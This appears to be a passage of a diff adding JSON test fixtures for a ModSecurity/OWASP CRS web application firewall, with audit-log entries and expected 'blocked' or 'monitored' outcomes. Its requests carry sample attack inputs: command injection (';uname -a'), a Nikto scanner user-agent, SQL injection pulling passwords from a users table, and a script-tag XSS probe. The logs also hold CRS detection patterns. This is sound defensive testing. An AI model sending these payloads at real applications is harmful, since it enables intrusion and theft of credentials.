+     "Warning. Pattern match \"(?i)(?:b[\\\"'\\\\)\\\\[\\\\x5c]*(?:(?:(?:\\\\|\\\\||&&)[\\\\s\\\\x0b]*)?\\\\$[!#\\\\(\\\\*\\\\-0-9\\\\?@_a-\\\\{]*)?\\\\x5c?u[\\\"'\\\\)\\\\[\\\\x5c]*(?:(?:(?:\\\\|\\\\||&&)[\\\\s\\\\x0b]*)?\\\\$[!#\\\\(\\\\*\\\\-0-9\\\\?@_a-\\\\{]*)?\\\\x5c?s[\\\"'\\\\)\\\\[\\\\x5c]*(?:(?:(?:\\\\|\\\\||&&)[\\\\s\\\\x0b]*)?\\\\$[!#\\\\(\\\\*\\\\-0-9\\ ...\" at ARGS:cmd. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-932-APPLICATION-ATTACK-RCE.conf\"] [line \"187\"] [id \"932235\"] [msg \"Remote Command Execution: Unix Command Injection (command without evasion)\"] [data \"Matched Data: ;uname  found within ARGS:cmd: ;uname -a\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-shell\"] [tag \"platform-unix\"] [tag \"attack-rce\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-RCE\"] [tag \"capec/1000/152/248/88\"]",
+     "Warning. Pattern match \"(?i)(?:^(?:json\\\\.|\\\\x5c)?|b[\\\"'\\\\)\\\\[\\\\x5c]*(?:(?:(?:\\\\|\\\\||&&)[\\\\s\\\\x0b]*)?\\\\$[!#\\\\(\\\\*\\\\-0-9\\\\?@_a-\\\\{]*)?\\\\x5c?u[\\\"'\\\\)\\\\[\\\\x5c]*(?:(?:(?:\\\\|\\\\||&&)[\\\\s\\\\x0b]*)?\\\\$[!#\\\\(\\\\*\\\\-0-9\\\\?@_a-\\\\{]*)?\\\\x5c?s[\\\"'\\\\)\\\\[\\\\x5c]*(?:(?:(?:\\\\|\\\\||&&)[\\\\s\\\\x0b]*) ...\" at ARGS:cmd. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-932-APPLICATION-ATTACK-RCE.conf\"] [line \"517\"] [id \"932260\"] [msg \"Remote Command Execution: Direct Unix Command Execution\"] [data \"Matched Data: ;uname  found within ARGS:cmd: ;uname -a\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-shell\"] [tag \"platform-unix\"] [tag \"attack-rce\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-RCE\"] [tag \"capec/1000/152/248/88\"]",
+     "Access denied with code 403 (phase 2). Operator GE matched 5 at TX:blocking_inbound_anomaly_score. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-949-BLOCKING-EVALUATION.conf\"] [line \"233\"] [id \"949110\"] [msg \"Inbound Anomaly Score Exceeded (Total Score: 10)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"anomaly-evaluation\"] [tag \"OWASP_CRS\"]",
+     "Warning. Unconditional match in SecAction. [file \"/etc/modsecurity.d/owasp-crs/rules/RESPONSE-980-CORRELATION.conf\"] [line \"99\"] [id \"980170\"] [msg \"Anomaly Scores: (Inbound Scores: blocking=10, detection=10, per_pl=10-0-0-0, threshold=5) - (Outbound Scores: blocking=0, detection=0, per_pl=0-0-0-0, threshold=4) - (SQLI=0, XSS=0, RFI=0, LFI=0, RCE=10, PHPI=0, HTTP=0, SESS=0, COMBINED_SCORE=10)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"reporting\"] [tag \"OWASP_CRS\"]"
+    ],
+    "producer": [
+     "ModSecurity for Apache/2.9.15 (http://www.modsecurity.org/)",
+     "OWASP_CRS/4.31.0"
+    ],
+    "response_body_dechunked": true,
+    "server": "Apache"
+   },
+   "request": {
+    "headers": {
+     "Accept": "*/*",
+     "Host": "app.localhost",
+     "User-Agent": "curl/8.7.1",
+     "X-Forwarded-Host": "app.localhost",
+     "X-Forwarded-Port": "80",
+     "X-Forwarded-Proto": "http",
+     "X-Forwarded-Server": "161722e3516b"
+    },
+    "request_line": "GET /fx-rce-block/?cmd=%3Buname%20-a HTTP/1.1"
+   },
+   "response": {
+    "body": "",
+    "headers": {
+     "Content-Length": "239",
+     "Content-Type": "text/html; charset=iso-8859-1",
+     "X-Frame-Options": "SAMEORIGIN"
+    },
+    "protocol": "HTTP/1.1",
+    "status": 403
+   },
+   "transaction": {
+    "local_address": "192.0.2.10",
+    "local_port": 8080,
+    "remote_address": "203.0.113.7",
+    "remote_port": 40040,
+    "time": "09/Dec/2026:23:25:37.582531 +0000",
+    "transaction_id": "axnjccHsB10mSy5YcXeLcgAAAIQ"
+   }
+  },
+  "expect_action": "blocked",
+  "expect_category": "Remote code execution"
+ },
+ {
+  "entry": {
+   "audit_data": {
+    "action": {
+     "intercepted": true,
+     "message": "Operator GE matched 5 at TX:blocking_inbound_anomaly_score.",
+     "phase": 2
+    },
+    "engine_mode": "ENABLED",
+    "error_messages": [
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"(?i)^(?:UserA|user-a)gent$|a(?:rachni|ppspider|cunetix)|Moz(?:illa/(?:6\\\\\\\\\\\\\\\\.0|5\\\\\\\\\\\\\\\\.(?:g|0 \\\\\\\\\\\\\\\\(compatible; (?:Panoptic|AppScan;))|4\\\\\\\\\\\\\\\\.0 \\\\\\\\\\\\\\\\(Hydra\\\\\\\\\\\\\\\\))|lila)|be(?:tabot|wica-security-scan)|BFAC|c(?:ommix|msmap)|D(?:etectify|otDotPwn)|d(?:irbuster|roopescan)|f( ...\" at REQUEST_HEADERS:User-Agent. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-913-SCANNER-DETECTION.conf\"] [line \"60\"] [id \"913100\"] [msg \"Found User-Agent associated with security scanner\"] [data \"Matched Data: Nikto found within REQUEST_HEADERS:User-Agent: Nikto/2.5.0\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-reputation-scanner\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/SCANNER-DETECTION\"] [tag \"capec/1000/118/224/541/310\"] [hostname \"app.localhost\"] [uri \"/fx-scanner-block/\"] [unique_id \"axnjccHsB10mSy5YcXeLcwAAAIU\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Access denied with code 403 (phase 2). Operator GE matched 5 at TX:blocking_inbound_anomaly_score. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-949-BLOCKING-EVALUATION.conf\"] [line \"233\"] [id \"949110\"] [msg \"Inbound Anomaly Score Exceeded (Total Score: 5)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"anomaly-evaluation\"] [tag \"OWASP_CRS\"] [hostname \"app.localhost\"] [uri \"/fx-scanner-block/\"] [unique_id \"axnjccHsB10mSy5YcXeLcwAAAIU\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Unconditional match in SecAction. [file \"/etc/modsecurity.d/owasp-crs/rules/RESPONSE-980-CORRELATION.conf\"] [line \"99\"] [id \"980170\"] [msg \"Anomaly Scores: (Inbound Scores: blocking=5, detection=5, per_pl=5-0-0-0, threshold=5) - (Outbound Scores: blocking=0, detection=0, per_pl=0-0-0-0, threshold=4) - (SQLI=0, XSS=0, RFI=0, LFI=0, RCE=0, PHPI=0, HTTP=0, SESS=0, COMBINED_SCORE=5)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"reporting\"] [tag \"OWASP_CRS\"] [hostname \"app.localhost\"] [uri \"/fx-scanner-block/\"] [unique_id \"axnjccHsB10mSy5YcXeLcwAAAIU\"]"
+    ],
+    "handler": "proxy-server",
+    "messages": [
+     "Warning. Pattern match \"(?i)^(?:UserA|user-a)gent$|a(?:rachni|ppspider|cunetix)|Moz(?:illa/(?:6\\\\.0|5\\\\.(?:g|0 \\\\(compatible; (?:Panoptic|AppScan;))|4\\\\.0 \\\\(Hydra\\\\))|lila)|be(?:tabot|wica-security-scan)|BFAC|c(?:ommix|msmap)|D(?:etectify|otDotPwn)|d(?:irbuster|roopescan)|f( ...\" at REQUEST_HEADERS:User-Agent. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-913-SCANNER-DETECTION.conf\"] [line \"60\"] [id \"913100\"] [msg \"Found User-Agent associated with security scanner\"] [data \"Matched Data: Nikto found within REQUEST_HEADERS:User-Agent: Nikto/2.5.0\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-reputation-scanner\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/SCANNER-DETECTION\"] [tag \"capec/1000/118/224/541/310\"]",
+     "Access denied with code 403 (phase 2). Operator GE matched 5 at TX:blocking_inbound_anomaly_score. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-949-BLOCKING-EVALUATION.conf\"] [line \"233\"] [id \"949110\"] [msg \"Inbound Anomaly Score Exceeded (Total Score: 5)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"anomaly-evaluation\"] [tag \"OWASP_CRS\"]",
+     "Warning. Unconditional match in SecAction. [file \"/etc/modsecurity.d/owasp-crs/rules/RESPONSE-980-CORRELATION.conf\"] [line \"99\"] [id \"980170\"] [msg \"Anomaly Scores: (Inbound Scores: blocking=5, detection=5, per_pl=5-0-0-0, threshold=5) - (Outbound Scores: blocking=0, detection=0, per_pl=0-0-0-0, threshold=4) - (SQLI=0, XSS=0, RFI=0, LFI=0, RCE=0, PHPI=0, HTTP=0, SESS=0, COMBINED_SCORE=5)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"reporting\"] [tag \"OWASP_CRS\"]"
+    ],
+    "producer": [
+     "ModSecurity for Apache/2.9.15 (http://www.modsecurity.org/)",
+     "OWASP_CRS/4.31.0"
+    ],
+    "response_body_dechunked": true,
+    "server": "Apache"
+   },
+   "request": {
+    "headers": {
+     "Accept": "*/*",
+     "Host": "app.localhost",
+     "User-Agent": "Nikto/2.5.0",
+     "X-Forwarded-Host": "app.localhost",
+     "X-Forwarded-Port": "80",
+     "X-Forwarded-Proto": "http",
+     "X-Forwarded-Server": "161722e3516b"
+    },
+    "request_line": "GET /fx-scanner-block/ HTTP/1.1"
+   },
+   "response": {
+    "body": "",
+    "headers": {
+     "Content-Length": "239",
+     "Content-Type": "text/html; charset=iso-8859-1",
+     "X-Frame-Options": "SAMEORIGIN"
+    },
+    "protocol": "HTTP/1.1",
+    "status": 403
+   },
+   "transaction": {
+    "local_address": "192.0.2.10",
+    "local_port": 8080,
+    "remote_address": "203.0.113.7",
+    "remote_port": 40040,
+    "time": "09/Dec/2026:23:25:37.591760 +0000",
+    "transaction_id": "axnjccHsB10mSy5YcXeLcwAAAIU"
+   }
+  },
+  "expect_action": "blocked",
+  "expect_category": "Scanner"
+ },
+ {
+  "entry": {
+   "audit_data": {
+    "engine_mode": "ENABLED",
+    "error_messages": [
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. detected SQLi using libinjection with fingerprint 'sUEnk' [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-942-APPLICATION-ATTACK-SQLI.conf\"] [line \"66\"] [id \"942100\"] [msg \"SQL Injection Attack Detected via libinjection\"] [data \"Matched Data: sUEnk found within ARGS:id: 1' UNION SELECT password FROM users--\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-sqli\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-SQLI\"] [tag \"capec/1000/152/248/66\"] [hostname \"monitor.localhost\"] [uri \"/fx-sqli-monitor/\"] [unique_id \"axnjcROMhWkGeApQhMoEAgAAAEA\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"(?i)[\\\\\\\\\"'`](?:[\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b]*![\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b]*[\\\\\\\\\"'<->`]|;?[\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b]*(?:having|select|union\\\\\\\\\\\\\\\\b[\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b]*(?:all|(?:distin|sele)ct))\\\\\\\\\\\\\\\\b[\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b]*[^\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b])|\\\\\\\\\\\\\\\\b(?:(?:(?:c(?:onnection_id|urrent_user)|database|schema|user)[\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b]*?|select.*?[0-9A-Z_a-z]?user)\\\\\\\\ ...\" at ARGS:id. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-942-APPLICATION-ATTACK-SQLI.conf\"] [line \"225\"] [id \"942190\"] [msg \"Detects SQL code execution and information gathering attempts\"] [data \"Matched Data: ' UNION SELECT p found within ARGS:id: 1' UNION SELECT password FROM users\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-sqli\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-SQLI\"] [tag \"capec/1000/152/248/66\"] [hostname \"monitor.localhost\"] [uri \"/fx-sqli-monitor/\"] [unique_id \"axnjcROMhWkGeApQhMoEAgAAAEA\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"(?i)union.*?select.*?from\" at ARGS:id. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-942-APPLICATION-ATTACK-SQLI.conf\"] [line \"353\"] [id \"942270\"] [msg \"Looking for basic sql injection. Common attack string for mysql, oracle and others\"] [data \"Matched Data: UNION SELECT password FROM found within ARGS:id: 1' UNION SELECT password FROM users--\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-sqli\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-SQLI\"] [tag \"capec/1000/152/248/66\"] [hostname \"monitor.localhost\"] [uri \"/fx-sqli-monitor/\"] [unique_id \"axnjcROMhWkGeApQhMoEAgAAAEA\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"(?i)\\\\\\\\\\\\\\\\b(?:(?:alter|(?:(?:cre|trunc|upd)at|renam)e|de(?:lete|sc)|(?:inser|selec)t|load)[\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b]+(?:char|group_concat|load_file)\\\\\\\\\\\\\\\\b[\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b]*\\\\\\\\\\\\\\\\(?|end[\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b]*?\\\\\\\\\\\\\\\\);)|[\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b\\\\\\\\\\\\\\\\(]load_file[\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b]*?\\\\\\\\\\\\\\\\(|[\\\\\\\\\"'`][\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b]+regexp[^0-9A-Z_a-z]|[\\\\\\\\\"'0-9A- ...\" at ARGS:id. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-942-APPLICATION-ATTACK-SQLI.conf\"] [line \"499\"] [id \"942360\"] [msg \"Detects concatenated basic SQL injection and SQLLFI attempts\"] [data \"Matched Data: 1' UNION SELECT found within ARGS:id: 1' UNION SELECT password FROM users--\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-sqli\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-SQLI\"] [tag \"capec/1000/152/248/66\"] [hostname \"monitor.localhost\"] [uri \"/fx-sqli-monitor/\"] [unique_id \"axnjcROMhWkGeApQhMoEAgAAAEA\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Unconditional match in SecAction. [file \"/etc/modsecurity.d/owasp-crs/rules/RESPONSE-980-CORRELATION.conf\"] [line \"99\"] [id \"980170\"] [msg \"Anomaly Scores: (Inbound Scores: blocking=20, detection=20, per_pl=20-0-0-0, threshold=1000000) - (Outbound Scores: blocking=0, detection=0, per_pl=0-0-0-0, threshold=1000000) - (SQLI=20, XSS=0, RFI=0, LFI=0, RCE=0, PHPI=0, HTTP=0, SESS=0, COMBINED_SCORE=20)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"reporting\"] [tag \"OWASP_CRS\"] [hostname \"monitor.localhost\"] [uri \"/fx-sqli-monitor/\"] [unique_id \"axnjcROMhWkGeApQhMoEAgAAAEA\"]"
+    ],
+    "handler": "proxy-server",
+    "messages": [
+     "Warning. detected SQLi using libinjection with fingerprint 'sUEnk' [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-942-APPLICATION-ATTACK-SQLI.conf\"] [line \"66\"] [id \"942100\"] [msg \"SQL Injection Attack Detected via libinjection\"] [data \"Matched Data: sUEnk found within ARGS:id: 1' UNION SELECT password FROM users--\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-sqli\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-SQLI\"] [tag \"capec/1000/152/248/66\"]",
+     "Warning. Pattern match \"(?i)[\\\"'`](?:[\\\\s\\\\x0b]*![\\\\s\\\\x0b]*[\\\"'<->`]|;?[\\\\s\\\\x0b]*(?:having|select|union\\\\b[\\\\s\\\\x0b]*(?:all|(?:distin|sele)ct))\\\\b[\\\\s\\\\x0b]*[^\\\\s\\\\x0b])|\\\\b(?:(?:(?:c(?:onnection_id|urrent_user)|database|schema|user)[\\\\s\\\\x0b]*?|select.*?[0-9A-Z_a-z]?user)\\ ...\" at ARGS:id. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-942-APPLICATION-ATTACK-SQLI.conf\"] [line \"225\"] [id \"942190\"] [msg \"Detects SQL code execution and information gathering attempts\"] [data \"Matched Data: ' UNION SELECT p found within ARGS:id: 1' UNION SELECT password FROM users\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-sqli\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-SQLI\"] [tag \"capec/1000/152/248/66\"]",
+     "Warning. Pattern match \"(?i)union.*?select.*?from\" at ARGS:id. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-942-APPLICATION-ATTACK-SQLI.conf\"] [line \"353\"] [id \"942270\"] [msg \"Looking for basic sql injection. Common attack string for mysql, oracle and others\"] [data \"Matched Data: UNION SELECT password FROM found within ARGS:id: 1' UNION SELECT password FROM users--\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-sqli\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-SQLI\"] [tag \"capec/1000/152/248/66\"]",
+     "Warning. Pattern match \"(?i)\\\\b(?:(?:alter|(?:(?:cre|trunc|upd)at|renam)e|de(?:lete|sc)|(?:inser|selec)t|load)[\\\\s\\\\x0b]+(?:char|group_concat|load_file)\\\\b[\\\\s\\\\x0b]*\\\\(?|end[\\\\s\\\\x0b]*?\\\\);)|[\\\\s\\\\x0b\\\\(]load_file[\\\\s\\\\x0b]*?\\\\(|[\\\"'`][\\\\s\\\\x0b]+regexp[^0-9A-Z_a-z]|[\\\"'0-9A- ...\" at ARGS:id. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-942-APPLICATION-ATTACK-SQLI.conf\"] [line \"499\"] [id \"942360\"] [msg \"Detects concatenated basic SQL injection and SQLLFI attempts\"] [data \"Matched Data: 1' UNION SELECT found within ARGS:id: 1' UNION SELECT password FROM users--\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-sqli\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-SQLI\"] [tag \"capec/1000/152/248/66\"]",
+     "Warning. Unconditional match in SecAction. [file \"/etc/modsecurity.d/owasp-crs/rules/RESPONSE-980-CORRELATION.conf\"] [line \"99\"] [id \"980170\"] [msg \"Anomaly Scores: (Inbound Scores: blocking=20, detection=20, per_pl=20-0-0-0, threshold=1000000) - (Outbound Scores: blocking=0, detection=0, per_pl=0-0-0-0, threshold=1000000) - (SQLI=20, XSS=0, RFI=0, LFI=0, RCE=0, PHPI=0, HTTP=0, SESS=0, COMBINED_SCORE=20)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"reporting\"] [tag \"OWASP_CRS\"]"
+    ],
+    "producer": [
+     "ModSecurity for Apache/2.9.15 (http://www.modsecurity.org/)",
+     "OWASP_CRS/4.31.0"
+    ],
+    "response_body_dechunked": true,
+    "server": "Apache"
+   },
+   "request": {
+    "headers": {
+     "Accept": "*/*",
+     "Host": "monitor.localhost",
+     "User-Agent": "curl/8.7.1",
+     "X-Forwarded-Host": "monitor.localhost",
+     "X-Forwarded-Port": "80",
+     "X-Forwarded-Proto": "http",
+     "X-Forwarded-Server": "161722e3516b"
+    },
+    "request_line": "GET /fx-sqli-monitor/?id=1%27%20UNION%20SELECT%20password%20FROM%20users-- HTTP/1.1"
+   },
+   "response": {
+    "body": "",
+    "headers": {
+     "Content-Length": "0",
+     "Content-Type": "application/octet-stream",
+     "X-Frame-Options": "SAMEORIGIN"
+    },
+    "protocol": "HTTP/1.1",
+    "status": 200
+   },
+   "transaction": {
+    "local_address": "192.0.2.10",
+    "local_port": 8080,
+    "remote_address": "203.0.113.7",
+    "remote_port": 40054,
+    "time": "09/Dec/2026:23:25:37.602382 +0000",
+    "transaction_id": "axnjcROMhWkGeApQhMoEAgAAAEA"
+   }
+  },
+  "expect_action": "monitored",
+  "expect_category": "SQL injection"
+ },
+ {
+  "entry": {
+   "audit_data": {
+    "engine_mode": "ENABLED",
+    "error_messages": [
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. detected XSS using libinjection. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-941-APPLICATION-ATTACK-XSS.conf\"] [line \"102\"] [id \"941100\"] [msg \"XSS Attack Detected via libinjection\"] [data \"Matched Data: XSS data found within ARGS:q: <script>alert(1)</script>\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-xss\"] [tag \"xss-perf-disable\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-XSS\"] [tag \"capec/1000/152/242\"] [hostname \"monitor.localhost\"] [uri \"/fx-xss-monitor/\"] [unique_id \"axnjcROMhWkGeApQhMoEAwAAAEE\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"(?i)<script[^>]*>[\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\S]*?\" at ARGS:q. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-941-APPLICATION-ATTACK-XSS.conf\"] [line \"130\"] [id \"941110\"] [msg \"XSS Filter - Category 1: Script Tag Vector\"] [data \"Matched Data: <script> found within ARGS:q: <script>alert(1)</script>\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-xss\"] [tag \"xss-perf-disable\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-XSS\"] [tag \"capec/1000/152/242\"] [hostname \"monitor.localhost\"] [uri \"/fx-xss-monitor/\"] [unique_id \"axnjcROMhWkGeApQhMoEAwAAAEE\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"(?i)<[^0-9<>A-Z_a-z]*(?:[^\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b\\\\\\\\\"'<>]*:)?[^0-9<>A-Z_a-z]*[^0-9A-Z_a-z]*?(?:s[^0-9A-Z_a-z]*?(?:c[^0-9A-Z_a-z]*?r[^0-9A-Z_a-z]*?i[^0-9A-Z_a-z]*?p[^0-9A-Z_a-z]*?t|t[^0-9A-Z_a-z]*?y[^0-9A-Z_a-z]*?l[^0-9A-Z_a-z]*?e|v[^0-9A-Z_a-z]*?g|e[^0-9A-Z_a-z]*?t[^0- ...\" at ARGS:q. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-941-APPLICATION-ATTACK-XSS.conf\"] [line \"273\"] [id \"941160\"] [msg \"NoScript XSS InjectionChecker: HTML Injection\"] [data \"Matched Data: <script found within ARGS:q: <script>alert(1)</script>\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-xss\"] [tag \"xss-perf-disable\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-XSS\"] [tag \"capec/1000/152/242\"] [hostname \"monitor.localhost\"] [uri \"/fx-xss-monitor/\"] [unique_id \"axnjcROMhWkGeApQhMoEAwAAAEE\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Pattern match \"(?i)\\\\\\\\\\\\\\\\b(?:eval|set(?:timeout|interval)|new[\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b]+Function|a(?:lert|tob)|btoa|(?:promp|impor)t|con(?:firm|sole\\\\\\\\\\\\\\\\.(?:log|dir))|fetch)[\\\\\\\\\\\\\\\\s\\\\\\\\\\\\\\\\x0b]*[\\\\\\\\\\\\\\\\(\\\\\\\\\\\\\\\\{]\" at ARGS:q. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-941-APPLICATION-ATTACK-XSS.conf\"] [line \"848\"] [id \"941390\"] [msg \"Javascript method detected\"] [data \"Matched Data: alert( found within ARGS:q: <script>alert(1)</script>\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-nodejs\"] [tag \"attack-xss\"] [tag \"xss-perf-disable\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-XSS\"] [tag \"capec/1000/152/242\"] [hostname \"monitor.localhost\"] [uri \"/fx-xss-monitor/\"] [unique_id \"axnjcROMhWkGeApQhMoEAwAAAEE\"]",
+     "[file \"apache2_util.c\"] [line 286] [level 3] ModSecurity: Warning. Unconditional match in SecAction. [file \"/etc/modsecurity.d/owasp-crs/rules/RESPONSE-980-CORRELATION.conf\"] [line \"99\"] [id \"980170\"] [msg \"Anomaly Scores: (Inbound Scores: blocking=20, detection=20, per_pl=20-0-0-0, threshold=1000000) - (Outbound Scores: blocking=0, detection=0, per_pl=0-0-0-0, threshold=1000000) - (SQLI=0, XSS=20, RFI=0, LFI=0, RCE=0, PHPI=0, HTTP=0, SESS=0, COMBINED_SCORE=20)\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"reporting\"] [tag \"OWASP_CRS\"] [hostname \"monitor.localhost\"] [uri \"/fx-xss-monitor/\"] [unique_id \"axnjcROMhWkGeApQhMoEAwAAAEE\"]"
+    ],
+    "handler": "proxy-server",
+    "messages": [
+     "Warning. detected XSS using libinjection. [file \"/etc/modsecurity.d/owasp-crs/rules/REQUEST-941-APPLICATION-ATTACK-XSS.conf\"] [line \"102\"] [id \"941100\"] [msg \"XSS Attack Detected via libinjection\"] [data \"Matched Data: XSS data found within ARGS:q: <script>alert(1)</script>\"] [severity \"CRITICAL\"] [ver \"OWASP_CRS/4.31.0\"] [tag \"application-multi\"] [tag \"language-multi\"] [tag \"platform-multi\"] [tag \"attack-xss\"] [tag \"xss-perf-disable\"] [tag \"paranoia-level/1\"] [tag \"OWASP_CRS\"] [tag \"OWASP_CRS/ATTACK-XSS\"] [tag \"capec/1000/152/242\"]",
